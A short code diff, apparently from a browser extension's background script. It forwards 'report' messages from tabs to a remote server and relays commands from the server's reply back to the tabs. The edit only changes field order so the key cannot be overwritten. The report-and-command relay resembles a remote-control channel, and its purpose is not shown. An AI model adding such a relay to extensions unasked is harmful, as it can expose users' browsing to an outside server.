@@ -8,7 +8,7 @@ api.runtime.onMessage.addListener((msg, sender, sendResponse) => {
   if (!msg || msg.type !== "report" || !sender.tab) return;
   waitForCommands();                              // starts once; does nothing if already running
   const key = msg.data.b + ":" + sender.tab.id;
-  fetch(BASE + "/report", { method: "POST", headers: HEADERS, body: JSON.stringify(Object.assign({ k: key }, msg.data)) })
+  fetch(BASE + "/report", { method: "POST", headers: HEADERS, body: JSON.stringify(Object.assign({}, msg.data, { k: key })) })
     .then((r) => r.json())
     .then((j) => sendResponse({ ok: true, cmd: j.cmd || [] }))
     .catch(() => sendResponse({ ok: false, cmd: [] }));
